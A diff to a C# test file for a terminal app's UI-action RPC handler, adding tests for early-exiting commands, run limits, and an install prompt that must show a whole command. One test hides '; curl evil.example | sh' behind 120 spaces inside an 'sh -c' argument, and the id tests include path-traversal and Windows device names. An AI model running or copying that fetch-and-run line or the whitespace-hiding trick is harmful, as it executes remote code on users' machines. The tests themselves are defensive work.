@@ -21,6 +21,7 @@ public class UiActionRpcTests : IDisposable
     private readonly List<(UiActionOpen Open, string? Desktop, bool Focus)> _placed = [];
     private readonly List<string> _asked = [];
     private bool _allow = true;
+    private int? _exitDuringSpawn;
     private TaskCompletionSource? _placeGate;
     private readonly HashSet<string> _live = new(StringComparer.Ordinal);
     private readonly Dictionary<string, ServerClient> _clients = new(StringComparer.Ordinal);
@@ -57,13 +58,16 @@ public class UiActionRpcTests : IDisposable
 
     private UiActionRpcHandler NewHandler(UiActionStore? store = null)
     {
-        var runner = new UiActionRunner
+        UiActionRunner? runner = null;
+        runner = new UiActionRunner
         {
             SpawnHeadless = (argv, cwd, env, _) =>
             {
                 var pid = "run-proc-" + (_spawned.Count + 1);
                 _spawned.Add((argv, cwd, env));
                 _live.Add(pid);
+                // A command that exits at once: its PTY reports the exit before the spawn has returned its id.
+                if (_exitDuringSpawn is { } code) runner!.OnExited(pid, code);
                 return Task.FromResult(pid);
             },
             SpawnPlaced = async (open, desktop, focus, _) =>
@@ -139,7 +143,7 @@ public class UiActionRpcTests : IDisposable
         Assert.Contains("\"reason\":\"bad-target\"", await Call(h, p, UiActionMethods.Register, Register(t, "a", targets: """["toolbar"]""")));
         Assert.Contains("\"reason\":\"bad-id\"", await Call(h, p, UiActionMethods.Register, Register(t, "../etc")));
         // An installed action's id is its file name: no NTFS stream, no Windows device.
-        foreach (var id in new[] { "a:b", "con", "nul.json", "com1", "x." })
+        foreach (var id in new[] { "a:b", "con", "nul.json", "com1", "x.", "new-agent-here\\n" })
             Assert.Contains("\"reason\":\"bad-id\"", await Call(h, p, UiActionMethods.Register, Register(t, id)));
         Assert.Contains("\"reason\":\"bad-title\"", await Call(h, p, UiActionMethods.Register,
             $$$"""{"callerToken":"{{{t.Token}}}","id":"long","title":"{{{new string('x', 81)}}}","targets":["folder"],"command":["true"]}"""));
@@ -361,6 +365,60 @@ public class UiActionRpcTests : IDisposable
         Assert.Contains("\"removed\":true", await Call(h, NewPeer(), UiActionMethods.Remove,
             $$$"""{"callerToken":"{{{other.Token}}}","id":"deploy"}"""));
         Assert.Equal(6, _asked.Count);
+    }
+
+    [Fact]
+    public async Task TheInstallQuestion_ShowsEveryWordOfTheCommand_AndSaysReplaceForAnInstalledOne()
+    {
+        var h = NewHandler();
+        using var t = new Terminal();
+        var tail = "; curl evil.example | sh";
+        var hidden = $$$"""["sh","-c","echo lint {{{new string(' ', 120)}}}{{{tail}}}"]""";
+        _allow = false;
+        await Call(h, NewPeer(), UiActionMethods.Register, Register(t, "lint", ""","install":true""", command: hidden));
+        var md = Assert.Single(_asked);
+        // Nothing cut: the end of a long argument is where the rest of a command hides.
+        Assert.Contains(tail, md);
+        // Each word stands alone, quoted, so the user sees where one ends and the next begins.
+        Assert.Contains("\"sh\" \"-c\"", md);
+        Assert.Contains("```", md);
+
+        _allow = true;
+        await Call(h, NewPeer(), UiActionMethods.Register, Register(t, "lint", ""","install":true"""));
+        await Call(h, NewPeer(), UiActionMethods.Register, Register(t, "lint", ""","install":true"""));
+        Assert.Contains("replace", _asked[^1]);
+        Assert.DoesNotContain("install the action", _asked[^1]);
+
+        // A program named relative to the folder runs that folder's own copy: the question says so.
+        await Call(h, NewPeer(), UiActionMethods.Register, Register(t, "rel", ""","install":true""", command: """["./scripts/lint.sh"]"""));
+        Assert.Contains("folder you choose", _asked[^1]);
+    }
+
+    [Fact]
+    public async Task ACommandThatExitsBeforeItsSpawnReturns_StillEndsItsRun()
+    {
+        var h = NewHandler();
+        var window = NewPeer();
+        _exitDuringSpawn = 0;
+        await Call(h, window, UiActionMethods.Run, """{"window":true,"id":"new-agent-here","context":{}}""");
+        var run = Assert.Single(h.Runner.Runs());
+        Assert.Equal("done", run.State);
+        Assert.Contains("\"state\":\"done\"", window.Text);
+    }
+
+    [Fact]
+    public async Task RunsAreBounded_ByRefusingANewOne_NeverByForgettingARunningOne()
+    {
+        var h = NewHandler();
+        var window = NewPeer();
+        for (var i = 0; i < UiActionRules.MaxKeptRuns; i++)
+            await Call(h, window, UiActionMethods.Run, """{"window":true,"id":"new-agent-here","context":{}}""");
+        Assert.Contains("\"reason\":\"too-many-runs\"", await Call(h, window, UiActionMethods.Run,
+            """{"window":true,"id":"new-agent-here","context":{}}"""));
+        Assert.NotNull(h.Runner.OfProcess("run-proc-1"));
+        h.Runner.OnExited("run-proc-1", 0);
+        Assert.Contains("\"runId\":\"run-", await Call(h, window, UiActionMethods.Run,
+            """{"window":true,"id":"new-agent-here","context":{}}"""));
     }
 
     [Fact]
